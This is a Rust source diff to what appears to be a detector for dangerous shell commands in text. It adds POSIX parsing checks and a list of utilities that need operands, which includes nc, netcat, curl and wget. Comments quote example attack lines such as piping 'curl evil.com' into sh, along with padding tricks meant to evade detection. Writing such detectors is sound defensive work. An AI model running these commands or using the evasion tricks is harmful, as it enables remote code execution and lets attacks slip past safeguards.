@@ -6,6 +6,7 @@
 
 mod lexer;
 mod parser;
+mod posix;
 
 use crate::profile::{
     ByteClass, ByteProfile, binary_policy, contains_ci, find_ci, has_local_telemetry_noise,
@@ -454,6 +455,54 @@ fn canonicalize_posix_cmd_path(raw: &[u8]) -> std::borrow::Cow<'_, [u8]> {
         }
     }
     std::borrow::Cow::Owned(out)
+}
+
+/// Utilities that exit with a usage error when given no operands (their
+/// POSIX or manual-page synopsis has a required operand).
+fn needs_operands(cmd: &[u8]) -> bool {
+    matches!(
+        cmd,
+        b"cp"
+            | b"mv"
+            | b"rm"
+            | b"ln"
+            | b"chmod"
+            | b"chown"
+            | b"chgrp"
+            | b"mkdir"
+            | b"rmdir"
+            | b"touch"
+            | b"tr"
+            | b"sed"
+            | b"grep"
+            | b"egrep"
+            | b"fgrep"
+            | b"awk"
+            | b"gawk"
+            | b"nawk"
+            | b"kill"
+            | b"sleep"
+            | b"wget"
+            | b"curl"
+            | b"nc"
+            | b"ncat"
+            | b"netcat"
+            | b"ssh"
+            | b"scp"
+            | b"rsync"
+            | b"ping"
+            | b"telnet"
+            | b"gcc"
+            | b"g++"
+            | b"cc"
+            | b"clang"
+            | b"tar"
+            | b"timeout"
+            | b"nohup"
+            | b"chroot"
+            | b"nsenter"
+            | b"xterm"
+    )
 }
 
 /// Extract `(is_abs_bin_path, is_rel_bin_path, basename_bytes)` from a command word.
@@ -939,9 +988,17 @@ fn judge_command(
     node: &CommandNode<'_>,
     slice: &[u8],
     context: &'static str,
-    noise_cache: &mut Option<bool>,
+    posix_view: &mut Option<(posix::PosixView, posix::PosixView)>,
     best: &mut Option<Finding>,
 ) {
+    // Whether `sh` would run this node at all (`posix.rs`): its line parses
+    // and the node starts where a simple command can start.
+    let mut posix_runs = || {
+        let (sh, zsh) =
+            posix_view.get_or_insert_with(|| (posix::view(slice, false), posix::view(slice, true)));
+        sh.runs_command_at(node.span.start) || zsh.runs_command_at(node.span.start)
+    };
+
     // 1. Reverse shell redirection (`/dev/tcp/...`, `/dev/udp/...`) in redirects or args.
     for r in &node.redirects {
         if contains_ci(&r.target.norm, b"/dev/tcp/") || contains_ci(&r.target.norm, b"/dev/udp/") {
@@ -1020,6 +1077,7 @@ fn judge_command(
                 && (!matches!(node.relation, CmdRelation::Start)
                     || !node.argv.is_empty()
                     || (is_leading_standalone && r.target.norm.starts_with(b"/")))
+                && (r.target.norm.contains(&b'\\') || posix_runs())
             {
                 // Local noise may not drop this High verdict (#159).
                 update_best(
@@ -1158,9 +1216,78 @@ fn judge_command(
         return;
     }
 
+    // A POSIX command must be one `sh` would run. cmd.exe and PowerShell
+    // commands are read by other grammars (`;` is no separator there, `^`
+    // escapes), so this does not apply to them.
+    if !is_windows_command(cmd) && !posix_runs() {
+        return;
+    }
+    // More reasons the command never does anything, from how it runs:
+    // - an output redirection to a directory (`tr>.`, `id>x/`) fails before
+    //   the command starts;
+    // - a shell or script interpreter with no arguments reads a script from
+    //   its standard input, so with no pipe or input redirection into it
+    //   (`cmd>D[`, `sh>out`) it reads the application's empty input;
+    // - a utility that needs operands (`cp`, `tr`, `curl`) fails without
+    //   them, whatever its output redirection (`mv>6z`);
+    // - `reg` and `make` do nothing dangerous without a subcommand
+    //   (`reg query HKLM\...`) or option (`make -f`, `make --eval=`): `make
+    //   it manually` is prose.
+    if node.redirects.iter().any(|r| {
+        let t: &[u8] = &r.target.norm;
+        matches!(r.kind, RedirKind::Out | RedirKind::Append)
+            && (t == b"." || t == b".." || t.ends_with(b"/") || t.ends_with(b"\\"))
+    }) {
+        return;
+    }
+    if node.argv.len() == 1
+        && (is_shell_interpreter(cmd)
+            || matches!(
+                cmd,
+                b"python" | b"python2" | b"python3" | b"perl" | b"ruby" | b"php" | b"node" | b"lua"
+            ))
+        && node.relation != CmdRelation::Chained(SepKind::Pipe)
+        && !node.redirects.iter().any(|r| {
+            matches!(
+                r.kind,
+                RedirKind::In | RedirKind::HereDoc | RedirKind::HereStr | RedirKind::ReadWrite
+            )
+        })
+    {
+        return;
+    }
+    if matches!(cmd, b"reg" | b"reg.exe")
+        && !node.argv.get(1).is_some_and(|a| {
+            const SUBCOMMANDS: [&[u8]; 12] = [
+                b"query", b"add", b"delete", b"copy", b"save", b"restore", b"load", b"unload",
+                b"compare", b"export", b"import", b"flags",
+            ];
+            SUBCOMMANDS.iter().any(|s| a.norm.eq_ignore_ascii_case(s))
+        })
+    {
+        return;
+    }
+    if node.argv.len() == 1
+        && needs_operands(cmd)
+        && !node.redirects.iter().any(|r| {
+            matches!(
+                r.kind,
+                RedirKind::In | RedirKind::HereDoc | RedirKind::HereStr | RedirKind::ReadWrite
+            )
+        })
+    {
+        return;
+    }
+    if cmd == b"make"
+        && !node.argv[1..]
+            .iter()
+            .any(|a| a.norm.starts_with(b"-") || a.norm.contains(&b'/'))
+    {
+        return;
+    }
+
     // Localized telemetry noise around THIS command span only (#159): never lets
     // prepending 56 bytes of noise exempt a clean trailing `; curl evil.com|sh`.
-    let _ = noise_cache;
     let local_noise = has_local_telemetry_noise(slice, node.span.clone());
 
     let has_args = !args.is_empty();
@@ -1677,9 +1804,9 @@ fn judge_command(
 
 fn evaluate_slice(slice: &[u8], context: &'static str, best: &mut Option<Finding>) -> bool {
     let parsed = parser::parse(slice);
-    let mut noise = None;
+    let mut posix_view = None;
     for node in &parsed.commands {
-        judge_command(node, slice, context, &mut noise, best);
+        judge_command(node, slice, context, &mut posix_view, best);
     }
     // When lexer/parser budgets exhaust before the end of `slice`, also inspect a
     // trailing 4 KiB window so prefix padding (`;a`×5000 + `; curl evil.com | sh`)
